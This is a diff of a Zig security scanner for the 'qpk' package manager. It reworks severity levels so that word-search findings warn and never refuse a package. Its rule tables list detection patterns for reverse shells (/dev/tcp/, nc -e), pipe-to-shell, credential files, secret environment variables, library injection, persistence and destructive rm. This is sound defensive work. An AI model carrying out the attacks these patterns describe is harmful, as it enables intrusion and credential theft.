@@ -15,12 +15,13 @@
 //!   HIGH `spoofed-weight-file` and are still fully text-scanned)
 //! - Flags unsafe deserialization weight formats (`.pkl`, `.pickle`, `.pt`, `.pth`, `.ckpt`, `.joblib`)
 //! - Flags unexpected Mach-O (32/64/Fat32/Fat64) / ELF / PE / ar / WebAssembly native binaries
-//!   outside anchored store dirs. During post-build install scanning (`fetcher.scanPackage`), at
-//!   most the single declared entrypoint shared library produced by an approved build (for any
-//!   package kind: `backend`, `kernel`, `model`, `lib`) is exempted from `unexpected-native-binary`,
-//!   and only after verifying it exists as a regular file whose header identifies a shared library
-//!   for the install target OS (`MH_DYLIB` on macOS, `ET_DYN` with no `PT_INTERP` on Linux). Pre-build downloaded
-//!   sources, `--no-build` installs, symlinks (`symlink-detected`), non-shared-library binaries
+//!   outside anchored store dirs. During post-build install scanning (`fetcher.scanPackage`), only
+//!   what an approved build made and the package declares (for any package kind: `backend`, `kernel`,
+//!   `model`, `lib`) is exempted from `unexpected-native-binary` (`fetcher.acceptedNativeFilesAlloc`):
+//!   the entrypoint shared library, and the executables under `bin:`. Each must be a regular file whose
+//!   header fits the install target (`MH_DYLIB` on macOS, `ET_DYN` with no `PT_INTERP` on Linux for the
+//!   library). Pre-build downloaded
+//!   sources, `--no-build` installs, symlinks (`symlink-detected`), all other native files
 //!   (executables, `ar` archives, WebAssembly), missing declared outputs, and any additional native
 //!   binary produced by the build's process group (which `tools.zig` tears down before `admitTree`
 //!   and scanning) remain strictly blocked.
@@ -28,22 +29,16 @@
 //!   real root `.git` storage (`objects`, `logs`, `refs` under a `manifest.isGitMetadataSegment` dir)
 //!   while text-scanning every hook and config (`hooks/*`, `config`, `config.worktree`,
 //!   `modules/*/hooks/*`, `modules/*/config`, `worktrees/*/config`)
-//! - Flags Unicode Trojan Source bidirectional control characters (U+061C, U+202A..U+202E, U+2066..U+2069)
-//! - Reads every file to its end with the same text rules: network exfiltration, credential
-//!   harvesting, persistence/privilege escalation, obfuscation, `DYLD_INSERT_LIBRARIES`, and unsafe
-//!   subprocess/build execution. Nothing guesses whether a file is text or data. Not read are native
-//!   binaries (refused or trusted, see above) and weights with a valid header. Two rules have a
-//!   smaller scope: tokenizer files may hold bidirectional marks, and `.zig` has no eval/exec rule.
-//! - A file with a NUL byte is read twice: each NUL as a space, and without the NULs. In such a file
-//!   the two shortest rules (pipe-to-shell, bidirectional marks) count only with text around them,
-//!   because their few bytes also occur by chance in data.
-//! - A NUL byte alone never refuses a file. A HIGH pattern refuses it, except in a file that holds a
-//!   NUL and has no script mark (script or source ending, `#!`, executable bit, Git hook): there the
-//!   finding is MEDIUM with `warn` set, and the install prints it and goes on.
-//! - Root-only `security.waive:` entries (`path`, `sha256`, `reason`) in `quickpack.yaml` apply
-//!   only during `qpk publish` to content-pinned text-heuristic findings and are ignored in
-//!   dependencies. They never waive symlinks, special files, unexpected native binaries, hidden
-//!   bidirectional Unicode marks, unsafe or spoofed weights, or unreadable files.
+//!
+//! The checks above are about what a file is, and only they refuse a package (HIGH). The word search
+//! reads what stands in a file and never refuses one (#2377), because the same words also occur in
+//! data: network exfiltration, credential harvesting, persistence/privilege escalation, obfuscation,
+//! `DYLD_INSERT_LIBRARIES`, unsafe subprocess/build execution, and, in files that can run, Unicode
+//! bidirectional control characters (U+061C, U+202A..U+202E, U+2066..U+2069).
+//! - It reads every file to its end, except native binaries and weights with a valid header.
+//! - A WARN finding is reported by an install. It is shown with its place if the file can run (script
+//!   or source ending, build file, `#!`, executable bit), and else only counted. A NOTE finding is
+//!   shown only by `qpk scan`, which lists everything.
 
 const std = @import("std");
 const fsopen = @import("fsopen");
@@ -51,6 +46,7 @@ const qsyaml = @import("qsyaml");
 const declaration = @import("declaration.zig");
 const manifest = @import("manifest.zig");
 const binary_inspect = @import("binary_inspect.zig");
+const process_scope = @import("process_scope.zig");
 
 const Allocator = std.mem.Allocator;
 
@@ -95,13 +91,18 @@ pub const ScanError = error{
 };
 
 pub const Severity = enum {
+    /// A file check. Refuses the package.
     high,
-    medium,
+    /// The word search. An install reports it and goes on.
+    warning,
+    /// The word search, for words that are common in honest code. Only `qpk scan` shows it.
+    note,
 
     pub fn label(self: Severity) []const u8 {
         return switch (self) {
             .high => "HIGH",
-            .medium => "MED",
+            .warning => "WARN",
+            .note => "NOTE",
         };
     }
 };
@@ -112,14 +113,8 @@ pub const Finding = struct {
     line: usize, // 0 for file-level findings
     rule: []const u8,
     detail: []u8,
-    /// True ONLY for line-level text-heuristic rules (`scanLine` / `scanBuildScriptLine`).
-    /// Structural, binary, symlink, special-file, bidi, NUL, unsafe/spoofed-weight,
-    /// unreadable, oversized, and depth findings always stay `false` and cannot be waived.
-    waivable: bool = false,
-    /// Does not refuse the package, but an install prints it (`WarningPrinter`).
-    warn: bool = false,
-    /// A short match without text around it. It is dropped when the file turns out to hold a NUL.
-    bare: bool = false,
+    /// A warning in a file that can run. `writeWarnings` shows its place.
+    listed: bool = false,
 
     pub fn deinit(self: *Finding, a: Allocator) void {
         a.free(self.path);
@@ -127,15 +122,17 @@ pub const Finding = struct {
     }
 };
 
-pub const SecurityWaiver = @import("security_policy.zig").SecurityWaiver;
-pub const SecurityPolicy = @import("security_policy.zig").SecurityPolicy;
+const BIDI_RULE = "trojan-bidi-unicode";
+/// Places that `writeWarnings` shows for one package.
+const MAX_SHOWN = 5;
 
 pub const ScanReport = struct {
     allocator: Allocator,
     files_scanned: usize = 0,
     bytes_scanned: u64 = 0,
     high_count: usize = 0,
-    medium_count: usize = 0,
+    warning_count: usize = 0,
+    note_count: usize = 0,
     findings: std.ArrayListUnmanaged(Finding) = .empty,
 
     pub fn init(allocator: Allocator) ScanReport {
@@ -147,15 +144,14 @@ pub const ScanReport = struct {
         self.findings.deinit(self.allocator);
     }
 
-    fn addFindingWithKind(
+    pub fn addFinding(
         self: *ScanReport,
         severity: Severity,
         path: []const u8,
         line: usize,
         rule: []const u8,
         detail: []const u8,
-        waivable: bool,
-    ) !void {
+    ) Allocator.Error!void {
         const p_dup = try self.allocator.dupe(u8, path);
         errdefer self.allocator.free(p_dup);
         const d_dup = try self.allocator.dupe(u8, detail);
@@ -166,67 +162,40 @@ pub const ScanReport = struct {
             .line = line,
             .rule = rule,
             .detail = d_dup,
-            .waivable = waivable,
         });
         switch (severity) {
             .high => self.high_count += 1,
-            .medium => self.medium_count += 1,
+            .warning => self.warning_count += 1,
+            .note => self.note_count += 1,
         }
     }
 
-    pub fn addFinding(
-        self: *ScanReport,
-        severity: Severity,
-        path: []const u8,
-        line: usize,
-        rule: []const u8,
-        detail: []const u8,
-    ) !void {
-        try self.addFindingWithKind(severity, path, line, rule, detail, false);
-    }
-
-    /// A MEDIUM finding that an install prints.
-    fn addWarning(self: *ScanReport, path: []const u8, rule: []const u8, detail: []const u8) !void {
-        try self.addFinding(.medium, path, 0, rule, detail);
-        self.findings.items[self.findings.items.len - 1].warn = true;
-    }
-};
-
-/// Prints the `warn` findings of the scans of one package, each of them once: a package is scanned
-/// again after a patch, an adapter and a build.
-pub const WarningPrinter = struct {
-    allocator: Allocator,
-    shown: std.StringHashMapUnmanaged(void) = .empty,
-
-    pub fn deinit(self: *WarningPrinter) void {
-        var it = self.shown.keyIterator();
-        while (it.next()) |k| self.allocator.free(k.*);
-        self.shown.deinit(self.allocator);
-    }
-
-    /// Returns the number of findings printed.
-    pub fn print(self: *WarningPrinter, report: *const ScanReport, package: []const u8) Allocator.Error!usize {
-        var printed: usize = 0;
-        for (report.findings.items) |f| {
-            if (!f.warn) continue;
-            const key = try std.fmt.allocPrint(self.allocator, "{s}:{d}:{s}", .{ f.path, f.line, f.rule });
-            errdefer self.allocator.free(key);
-            const slot = try self.shown.getOrPut(self.allocator, key);
-            if (slot.found_existing) {
-                self.allocator.free(key);
-                continue;
-            }
-            printed += 1;
-            if (f.line > 0) {
-                std.debug.print("qpk: [WARN] {s}:{d} ({s}): {s}\n", .{ f.path, f.line, f.rule, f.detail });
-            } else {
-                std.debug.print("qpk: [WARN] {s} ({s}): {s}\n", .{ f.path, f.rule, f.detail });
+    /// The warnings as lines of the question before a build: at most `MAX_SHOWN` places in files that
+    /// can run or that `build_command` names, then the number of the others. Hidden marks come first,
+    /// because nobody can see them in the file. `root` is the folder that was scanned.
+    pub fn writeWarnings(self: *const ScanReport, w: *std.Io.Writer, root: []const u8, build_command: []const u8) std.Io.Writer.Error!void {
+        if (self.warning_count == 0) return;
+        try w.print("\n  the word search found {d} place(s) to look at:", .{self.warning_count});
+        var shown: usize = 0;
+        for ([_]bool{ true, false }) |hidden_marks| {
+            for (self.findings.items) |f| {
+                if (shown == MAX_SHOWN) break;
+                if (f.severity != .warning or std.mem.eql(u8, f.rule, BIDI_RULE) != hidden_marks) continue;
+                if (!f.listed and std.mem.indexOf(u8, build_command, pathBasename(f.path)) == null) continue;
+                const path = if (std.mem.startsWith(u8, f.path, root)) std.mem.trimStart(u8, f.path[root.len..], "/") else f.path;
+                try w.print("\n    {f}:{d} ({s}): {s}", .{ manifest.ScreenText{ .text = path }, f.line, f.rule, f.detail });
+                shown += 1;
             }
         }
-        if (printed > 0) {
-            std.debug.print("qpk: security scan of '{s}': {d} warning(s), not refused\n", .{ package, printed });
-        }
-        return printed;
+        if (shown < self.warning_count) try w.print("\n    {d} more, not shown", .{self.warning_count - shown});
+    }
+
+    /// The one line about the warnings where no question shows them.
+    pub fn printWarningCount(self: *const ScanReport, package: []const u8) void {
+        if (self.warning_count == 0) return;
+        std.debug.print("qpk: note: the word search found {d} place(s) to look at in '{s}' and refuses nothing; {f} lists them\n", .{
+            self.warning_count, package, process_scope.here(&.{.{ .id = .scan }}),
+        });
     }
 };
 
@@ -240,45 +209,45 @@ const PatternRule = struct {
 };
 
 const TEXT_RULES = [_]PatternRule{
-    // Network exfiltration / reverse shells (pipe-to-shell handled by `pipeToShellEnd`)
-    .{ .needle = "/dev/tcp/", .severity = .high, .rule = "reverse-shell" },
-    .{ .needle = "nc -e", .severity = .high, .rule = "reverse-shell", .require_word_start = true },
-    .{ .needle = "curl ", .severity = .medium, .rule = "network-tool", .require_word_start = true },
-    .{ .needle = "wget ", .severity = .medium, .rule = "network-tool", .require_word_start = true },
+    // Network exfiltration / reverse shells (pipe-to-shell handled by `pipesToShell`)
+    .{ .needle = "/dev/tcp/", .severity = .warning, .rule = "reverse-shell" },
+    .{ .needle = "nc -e", .severity = .warning, .rule = "reverse-shell", .require_word_start = true },
+    .{ .needle = "curl ", .severity = .note, .rule = "network-tool", .require_word_start = true },
+    .{ .needle = "wget ", .severity = .note, .rule = "network-tool", .require_word_start = true },
     // Credential & secret harvesting
-    .{ .needle = ".ssh/id_", .severity = .high, .rule = "credential-access" },
-    .{ .needle = ".aws/credentials", .severity = .high, .rule = "credential-access" },
-    .{ .needle = "AWS_SECRET_ACCESS_KEY", .severity = .high, .rule = "secret-env" },
-    .{ .needle = "OPENAI_API_KEY", .severity = .high, .rule = "secret-env" },
-    .{ .needle = "ANTHROPIC_API_KEY", .severity = .high, .rule = "secret-env" },
-    .{ .needle = declaration.GITHUB_TOKEN_VAR, .severity = .medium, .rule = "secret-env" },
-    .{ .needle = declaration.HF_TOKEN_VAR, .severity = .medium, .rule = "secret-env" },
-    .{ .needle = "find-generic-password", .severity = .high, .rule = "keychain-access" },
+    .{ .needle = ".ssh/id_", .severity = .warning, .rule = "credential-access" },
+    .{ .needle = ".aws/credentials", .severity = .warning, .rule = "credential-access" },
+    .{ .needle = "AWS_SECRET_ACCESS_KEY", .severity = .warning, .rule = "secret-env" },
+    .{ .needle = "OPENAI_API_KEY", .severity = .warning, .rule = "secret-env" },
+    .{ .needle = "ANTHROPIC_API_KEY", .severity = .warning, .rule = "secret-env" },
+    .{ .needle = declaration.GITHUB_TOKEN_VAR, .severity = .note, .rule = "secret-env" },
+    .{ .needle = declaration.HF_TOKEN_VAR, .severity = .note, .rule = "secret-env" },
+    .{ .needle = "find-generic-password", .severity = .warning, .rule = "keychain-access" },
     // Persistence & library injection
-    .{ .needle = "DYLD_INSERT_LIBRARIES", .severity = .high, .rule = "dylib-injection" },
-    .{ .needle = "LD_PRELOAD", .severity = .high, .rule = "so-injection" },
-    .{ .needle = "launchctl load", .severity = .high, .rule = "persistence" },
-    .{ .needle = "crontab ", .severity = .high, .rule = "persistence", .require_word_start = true },
-    .{ .needle = "sudo ", .severity = .high, .rule = "priv-escalation", .require_word_start = true },
-    .{ .needle = "rm -rf /", .severity = .high, .rule = "destructive-rm" },
+    .{ .needle = "DYLD_INSERT_LIBRARIES", .severity = .warning, .rule = "dylib-injection" },
+    .{ .needle = "LD_PRELOAD", .severity = .warning, .rule = "so-injection" },
+    .{ .needle = "launchctl load", .severity = .warning, .rule = "persistence" },
+    .{ .needle = "crontab ", .severity = .warning, .rule = "persistence", .require_word_start = true },
+    .{ .needle = "sudo ", .severity = .warning, .rule = "priv-escalation", .require_word_start = true },
+    .{ .needle = "rm -rf /", .severity = .warning, .rule = "destructive-rm" },
     // Obfuscation / unsafe dynamic execution (`trust_remote_code = true` handled by `trustRemoteCodeAt`)
-    .{ .needle = "base64 -d", .severity = .high, .rule = "obfuscated-payload" },
-    .{ .needle = "base64 --decode", .severity = .high, .rule = "obfuscated-payload" },
-    .{ .needle = "pickle.loads", .severity = .high, .rule = "unsafe-pickle" },
-    .{ .needle = "torch.load(", .severity = .high, .rule = "unsafe-torch-load" },
-    .{ .needle = "os.system(", .severity = .medium, .rule = "shell-exec" },
-    .{ .needle = "subprocess.Popen", .severity = .medium, .rule = "shell-exec", .require_word_end = true },
-    .{ .needle = "subprocess.run", .severity = .medium, .rule = "shell-exec", .require_word_end = true },
-    .{ .needle = "subprocess.call", .severity = .medium, .rule = "shell-exec", .require_word_end = true },
-    .{ .needle = "addSystemCommand", .severity = .medium, .rule = "build-exec", .require_word_start = true, .require_word_end = true },
-    .{ .needle = "std.process.Child", .severity = .medium, .rule = "process-spawn", .require_word_start = true, .require_word_end = true },
+    .{ .needle = "base64 -d", .severity = .warning, .rule = "obfuscated-payload" },
+    .{ .needle = "base64 --decode", .severity = .warning, .rule = "obfuscated-payload" },
+    .{ .needle = "pickle.loads", .severity = .warning, .rule = "unsafe-pickle" },
+    .{ .needle = "torch.load(", .severity = .warning, .rule = "unsafe-torch-load" },
+    .{ .needle = "os.system(", .severity = .note, .rule = "shell-exec" },
+    .{ .needle = "subprocess.Popen", .severity = .note, .rule = "shell-exec", .require_word_end = true },
+    .{ .needle = "subprocess.run", .severity = .note, .rule = "shell-exec", .require_word_end = true },
+    .{ .needle = "subprocess.call", .severity = .note, .rule = "shell-exec", .require_word_end = true },
+    .{ .needle = "addSystemCommand", .severity = .note, .rule = "build-exec", .require_word_start = true, .require_word_end = true },
+    .{ .needle = "std.process.Child", .severity = .note, .rule = "process-spawn", .require_word_start = true, .require_word_end = true },
 };
 
 // Dynamic source evaluation builtins. Zig has no runtime `eval`/`exec`, so only these rules are
 // skipped for `.zig` sources (where `fn eval(` and `p.eval()` are ordinary identifiers).
 const DYNAMIC_CODE_RULES = [_]PatternRule{
-    .{ .needle = "eval(", .severity = .medium, .rule = "dynamic-eval", .require_word_start = true },
-    .{ .needle = "exec(", .severity = .medium, .rule = "dynamic-exec", .require_word_start = true },
+    .{ .needle = "eval(", .severity = .note, .rule = "dynamic-eval", .require_word_start = true },
+    .{ .needle = "exec(", .severity = .note, .rule = "dynamic-exec", .require_word_start = true },
 };
 
 const UNSAFE_WEIGHT_EXTS = [_][]const u8{
@@ -290,7 +259,8 @@ const UNSAFE_WEIGHT_EXTS = [_][]const u8{
     ".joblib",
 };
 
-const KNOWN_TEXT_EXTS = [_][]const u8{
+/// Endings of files that something runs, compiles or follows.
+const RUNNABLE_EXTS = [_][]const u8{
     ".sh",
     ".bash",
     ".zsh",
@@ -319,16 +289,10 @@ const KNOWN_TEXT_EXTS = [_][]const u8{
     ".cmake",
     ".mk",
     ".toml",
-    ".json",
     ".yaml",
     ".yml",
-    ".patch",
-    ".diff",
-    ".md",
-    ".txt",
 };
 
-const MAX_TEXT_SCAN_BYTES: u64 = 2 * 1024 * 1024; // 2 MiB threshold before emitting oversized-text-file
 const MAX_SAFETENSORS_HDR_BYTES: u64 = 128 * 1024 * 1024; // 128 MiB max valid safetensors JSON header
 const MIN_CHUNK_SIZE: usize = 4 * 1024;
 const CHUNK_SIZE: usize = 256 * 1024;
@@ -370,47 +334,10 @@ fn isMakefile(path: []const u8) bool {
         std.ascii.endsWithIgnoreCase(base, ".mk");
 }
 
-fn isKnownTextExt(path: []const u8) bool {
-    if (isMakefile(path) or isCMakeFile(path)) return true;
-    for (KNOWN_TEXT_EXTS) |ext| {
+fn canRun(path: []const u8, first_bytes: []const u8, executable: bool) bool {
+    if (executable or isBuildScript(path) or std.mem.startsWith(u8, first_bytes, "#!")) return true;
+    for (RUNNABLE_EXTS) |ext| {
         if (std.ascii.endsWithIgnoreCase(path, ext)) return true;
-    }
-    return false;
-}
-
-fn isGitHookOrConfigSubpath(segs: []const []const u8) bool {
-    if (segs.len == 0) return false;
-    if (segs.len == 1) {
-        return std.ascii.eqlIgnoreCase(segs[0], "config") or
-            std.ascii.eqlIgnoreCase(segs[0], "config.worktree");
-    }
-    if (std.ascii.eqlIgnoreCase(segs[0], "hooks")) return true;
-    if (std.ascii.eqlIgnoreCase(segs[0], "modules") or
-        std.ascii.eqlIgnoreCase(segs[0], "worktrees"))
-    {
-        var i: usize = 1;
-        while (i + 1 < segs.len) : (i += 1) {
-            if (isGitHookOrConfigSubpath(segs[i + 1 ..])) return true;
-        }
-        return false;
-    }
-    return false;
-}
-
-fn isGitHookOrConfig(path: []const u8) bool {
-    var seg_buf: [MAX_SCAN_DEPTH + 16][]const u8 = undefined;
-    var count: usize = 0;
-    var it = std.mem.tokenizeScalar(u8, path, '/');
-    while (it.next()) |seg| {
-        if (count >= seg_buf.len) break;
-        seg_buf[count] = seg;
-        count += 1;
-    }
-    const segs = seg_buf[0..count];
-    for (segs, 0..) |seg, idx| {
-        if (manifest.isGitMetadataSegment(seg)) {
-            if (isGitHookOrConfigSubpath(segs[idx + 1 ..])) return true;
-        }
     }
     return false;
 }
@@ -518,91 +445,16 @@ fn nextBidi(bytes: []const u8, start: usize) ?usize {
         }
         const end = @min(i + VEC, bytes.len);
         while (i < end) : (i += 1) {
-            if (bidiLen(bytes[i..]) > 0) return i;
+            if (startsWithBidi(bytes[i..])) return i;
         }
     }
     return null;
 }
 
-fn bidiLen(b: []const u8) usize {
-    if (b.len >= 2 and b[0] == 0xD8 and b[1] == 0x9C) return 2;
-    if (b.len >= 3 and b[0] == 0xE2) {
-        if (b[1] == 0x80 and b[2] >= 0xAA and b[2] <= 0xAE) return 3;
-        if (b[1] == 0x81 and b[2] >= 0xA6 and b[2] <= 0xA9) return 3;
-    }
-    return 0;
-}
-
-/// Length of the character at the start of `b` when it is text: valid UTF-8, and no control
-/// character but tab and line break. Otherwise 0.
-fn textCharLen(b: []const u8) usize {
-    const n: usize = switch (b[0]) {
-        '\t', '\r', '\n', 0x20...0x7e => return 1,
-        0xC2...0xDF => 2,
-        0xE0...0xEF => 3,
-        0xF0...0xF4 => 4,
-        else => return 0,
-    };
-    return if (n <= b.len and std.unicode.utf8ValidateSlice(b[0..n])) n else 0;
-}
-
-/// Length of the text character that ends right before `end`, or 0.
-fn textCharLenBefore(b: []const u8, end: usize) usize {
-    for (1..@min(end, 4) + 1) |n| {
-        if (textCharLen(b[end - n .. end]) == n) return n;
-    }
-    return 0;
-}
-
-fn isBlank(c: u8) bool {
-    return c == ' ' or c == '\t' or c == '\r' or c == '\n';
-}
-
-const NEAR_BYTES = 64;
-
-/// A space or line break at most `NEAR_BYTES` before `at`, with only text in between.
-fn blankBefore(b: []const u8, at: usize) bool {
-    var k = at;
-    while (k > 0 and at - k < NEAR_BYTES) {
-        if (isBlank(b[k - 1])) return true;
-        const n = textCharLenBefore(b, k);
-        if (n == 0) return false;
-        k -= n;
-    }
-    return k == 0;
-}
-
-fn blankAfter(b: []const u8, at: usize) bool {
-    var k = at;
-    while (k < b.len and k - at < NEAR_BYTES) {
-        if (isBlank(b[k])) return true;
-        const n = textCharLen(b[k..]);
-        if (n == 0) return false;
-        k += n;
-    }
-    return k == b.len;
-}
-
-/// In a file with a NUL, a bidirectional mark counts only inside `MIN_BIDI_TEXT` bytes of text that
-/// hold a space or line break near it. In 229 MB of real binary files a rule without this matched
-/// 8895 times, and with it never.
-const MIN_BIDI_TEXT = 24;
-
-fn bidiInText(b: []const u8, at: usize) bool {
-    const after = at + bidiLen(b[at..]);
-    var lo = at;
-    while (lo > 0 and at - lo < MIN_BIDI_TEXT) {
-        const n = textCharLenBefore(b, lo);
-        if (n == 0) break;
-        lo -= n;
-    }
-    var hi = after;
-    while (hi < b.len and hi - after < MIN_BIDI_TEXT) {
-        const n = textCharLen(b[hi..]);
-        if (n == 0) break;
-        hi += n;
-    }
-    return hi - lo >= MIN_BIDI_TEXT and (blankBefore(b, at) or blankAfter(b, after));
+fn startsWithBidi(b: []const u8) bool {
+    if (b.len >= 2 and b[0] == 0xD8 and b[1] == 0x9C) return true;
+    if (b.len < 3 or b[0] != 0xE2) return false;
+    return (b[1] == 0x80 and b[2] >= 0xAA and b[2] <= 0xAE) or (b[1] == 0x81 and b[2] >= 0xA6 and b[2] <= 0xA9);
 }
 
 fn isIdentChar(c: u8) bool {
@@ -632,14 +484,14 @@ fn indexOfPosIgnoreCase(haystack: []const u8, start_index: usize, needle: []cons
 
 /// Detect shell-pipe execution such as `| sh`, `|sh`, `| /bin/sh`, `| bash`, `| zsh`,
 /// `| /usr/bin/env bash` while ignoring logical OR `||` and identifier prefixes like `| shift`.
-/// Takes the position of the bar and returns the end of the shell name.
-fn pipeToShellEnd(line: []const u8, bar: usize) ?usize {
-    if (bar > 0 and line[bar - 1] == '|') return null;
-    if (bar + 1 < line.len and line[bar + 1] == '|') return null;
+/// Takes the position of the bar.
+fn pipesToShell(line: []const u8, bar: usize) bool {
+    if (bar > 0 and line[bar - 1] == '|') return false;
+    if (bar + 1 < line.len and line[bar + 1] == '|') return false;
 
     var j = bar + 1;
     while (j < line.len and (line[j] == ' ' or line[j] == '\t')) : (j += 1) {}
-    if (j >= line.len) return null;
+    if (j >= line.len) return false;
 
     var rem = line[j..];
     for ([_][]const u8{ "/usr/local/bin/", "/usr/bin/", "/bin/" }) |dir| {
@@ -657,8 +509,7 @@ fn pipeToShellEnd(line: []const u8, bar: usize) ?usize {
 
     for ([_][]const u8{ "bash", "zsh", "sh" }) |sh| {
         if (!startsWithIgnoreCase(rem, sh)) continue;
-        const end = line.len - rem.len + sh.len;
-        if (rem.len == sh.len) return end;
+        if (rem.len == sh.len) return true;
         const next = rem[sh.len];
         if (isIdentChar(next) or next == ',' or next == '.' or next == ':' or next == '[' or next == '(' or next == '=') continue;
         // Ignore Zig payload captures like `for (shapes) |sh| {` where `|sh|` has no piped command.
@@ -668,32 +519,10 @@ fn pipeToShellEnd(line: []const u8, bar: usize) ?usize {
                 continue;
             }
         }
-        return end;
+        return true;
     }
-    return null;
+    return false;
 }
-
-/// In a file with a NUL, a pipe to a shell counts only as part of a command: a space or the start of
-/// the line before the bar, only text in between, and the end of a command after the shell name.
-/// The distance to the space has no limit.
-const PipeGuard = struct {
-    /// Position after the last bar looked at, and its answer. The next walk stops there, so a line
-    /// full of bars is still read only once.
-    known_to: usize = 0,
-    blank: bool = true,
-
-    fn inText(self: *PipeGuard, raw_line: []const u8, bar: usize, end: usize) bool {
-        var k = bar;
-        const blank = while (k > self.known_to) {
-            if (isBlank(raw_line[k - 1])) break true;
-            const n = textCharLenBefore(raw_line, k);
-            if (n == 0) break false;
-            k -= n;
-        } else self.blank;
-        self.* = .{ .known_to = bar + 1, .blank = blank };
-        return blank and (end == raw_line.len or std.mem.indexOfScalar(u8, " \t\r;&|)<>\"'`}\\$\x00", raw_line[end]) != null);
-    }
-};
 
 /// Detect `trust_remote_code=True` (with optional spaces around `=`, case-insensitive).
 fn trustRemoteCodeAt(line: []const u8, from: usize, to: usize) ?usize {
@@ -759,7 +588,7 @@ const SUSPECTS: SuspectTable = blk: {
     @setEvalBranchQuota(20_000);
     var t: SuspectTable = .{ .row = @splat(0), .needles = @splat(@splat(.{})) };
     var used: u8 = 0;
-    for (TEXT_RULES ++ DYNAMIC_CODE_RULES ++ [_]PatternRule{.{ .needle = TRUST_REMOTE_CODE, .severity = .high, .rule = "" }}) |rule| {
+    for (TEXT_RULES ++ DYNAMIC_CODE_RULES ++ [_]PatternRule{.{ .needle = TRUST_REMOTE_CODE, .severity = .warning, .rule = "" }}) |rule| {
         if (rule.needle.len <= SUSPECT_STRIDE) @compileError("needle too short for the search: " ++ rule.needle);
         for (0..SUSPECT_STRIDE) |offset| {
             const pair = foldedPair(rule.needle[offset], rule.needle[offset + 1]);
@@ -795,7 +624,7 @@ fn nextSuspect(b: []const u8, start: usize) ?usize {
 fn firstSuspectIn(b: []const u8, lo: usize, hi: usize, start: usize) ?usize {
     var first: ?usize = null;
     for (lo..hi) |i| {
-        if (b[i] == '|' and i >= start and pipeToShellEnd(b, i) != null) first = @min(first orelse i, i);
+        if (b[i] == '|' and i >= start and pipesToShell(b, i)) first = @min(first orelse i, i);
         if (i % SUSPECT_STRIDE != 0 or i + 1 == b.len) continue;
         const row = SUSPECTS.row[foldedPair(b[i], b[i + 1])];
         if (row == 0) continue;
@@ -862,19 +691,19 @@ fn matchesCmakeFileDownload(line: []const u8) bool {
 /// Detect `execute_process(... curl/wget/sh ...)` or `COMMAND <curl|wget|sh|bash|...>` in CMake files.
 fn matchesCmakeHostileCommand(line: []const u8) bool {
     const has_exec = indexOfPosIgnoreCase(line, 0, "execute_process") != null;
-    const has_cmd = ruleMatchesLine(line, .{ .needle = "COMMAND", .severity = .high, .rule = "cmake-hostile-command", .require_word_start = true, .require_word_end = true, .ignore_case = true });
+    const has_cmd = ruleMatchesLine(line, .{ .needle = "COMMAND", .severity = .warning, .rule = "cmake-hostile-command", .require_word_start = true, .require_word_end = true, .ignore_case = true });
     if (!has_exec and !has_cmd) return false;
 
     const hostile_tokens = [_][]const u8{
         "curl", "wget", "/bin/sh", "/bin/bash", "bash", "zsh", "ncat", "python", "python3", "perl", "base64",
     };
     for (hostile_tokens) |tok| {
-        if (ruleMatchesLine(line, .{ .needle = tok, .severity = .high, .rule = "cmake-hostile-command", .require_word_start = true, .require_word_end = true, .ignore_case = true })) {
+        if (ruleMatchesLine(line, .{ .needle = tok, .severity = .warning, .rule = "cmake-hostile-command", .require_word_start = true, .require_word_end = true, .ignore_case = true })) {
             return true;
         }
     }
     // Match standalone `sh` token after `COMMAND` or inside `execute_process(...)`.
-    if (ruleMatchesLine(line, .{ .needle = "sh", .severity = .high, .rule = "cmake-hostile-command", .require_word_start = true, .require_word_end = true, .ignore_case = false })) {
+    if (ruleMatchesLine(line, .{ .needle = "sh", .severity = .warning, .rule = "cmake-hostile-command", .require_word_start = true, .require_word_end = true, .ignore_case = false })) {
         return true;
     }
     return false;
@@ -889,46 +718,46 @@ fn scanBuildScriptLine(scan: *FileScan, l: Line) !void {
     const line = l.text;
     if (isCargoBuildScript(path)) {
         if (matchesCargoHostileCommand(line)) {
-            try scan.hit(.high, "cargo-build-shell", l, 0, .sure);
+            try scan.hit(.warning, "cargo-build-shell", l, 0);
         }
         const cargo_high_rules = [_]PatternRule{
-            .{ .needle = "std::net::", .severity = .high, .rule = "cargo-build-network" },
-            .{ .needle = "TcpStream", .severity = .high, .rule = "cargo-build-network", .require_word_start = true, .require_word_end = true },
-            .{ .needle = "UdpSocket", .severity = .high, .rule = "cargo-build-network", .require_word_start = true, .require_word_end = true },
-            .{ .needle = "reqwest::", .severity = .high, .rule = "cargo-build-network" },
-            .{ .needle = "ureq::", .severity = .high, .rule = "cargo-build-network" },
-            .{ .needle = "env::vars(", .severity = .high, .rule = "cargo-build-env-exfil" },
-            .{ .needle = "env::vars_os(", .severity = .high, .rule = "cargo-build-env-exfil" },
+            .{ .needle = "std::net::", .severity = .warning, .rule = "cargo-build-network" },
+            .{ .needle = "TcpStream", .severity = .warning, .rule = "cargo-build-network", .require_word_start = true, .require_word_end = true },
+            .{ .needle = "UdpSocket", .severity = .warning, .rule = "cargo-build-network", .require_word_start = true, .require_word_end = true },
+            .{ .needle = "reqwest::", .severity = .warning, .rule = "cargo-build-network" },
+            .{ .needle = "ureq::", .severity = .warning, .rule = "cargo-build-network" },
+            .{ .needle = "env::vars(", .severity = .warning, .rule = "cargo-build-env-exfil" },
+            .{ .needle = "env::vars_os(", .severity = .warning, .rule = "cargo-build-env-exfil" },
         };
         for (cargo_high_rules) |rule| {
-            if (ruleMatchesLine(line, rule)) try scan.hit(rule.severity, rule.rule, l, 0, .sure);
+            if (ruleMatchesLine(line, rule)) try scan.hit(rule.severity, rule.rule, l, 0);
         }
-        if (ruleMatchesLine(line, .{ .needle = "Command::new(", .severity = .medium, .rule = "cargo-build-exec" }) or
-            ruleMatchesLine(line, .{ .needle = "std::process::Command", .severity = .medium, .rule = "cargo-build-exec" }))
+        if (ruleMatchesLine(line, .{ .needle = "Command::new(", .severity = .note, .rule = "cargo-build-exec" }) or
+            ruleMatchesLine(line, .{ .needle = "std::process::Command", .severity = .note, .rule = "cargo-build-exec" }))
         {
-            try scan.hit(.medium, "cargo-build-exec", l, 0, .sure);
+            try scan.hit(.note, "cargo-build-exec", l, 0);
         }
     } else if (isCMakeFile(path)) {
         if (matchesCmakeFileDownload(line)) {
-            try scan.hit(.high, "cmake-download", l, 0, .sure);
+            try scan.hit(.warning, "cmake-download", l, 0);
         }
         if (matchesCmakeHostileCommand(line)) {
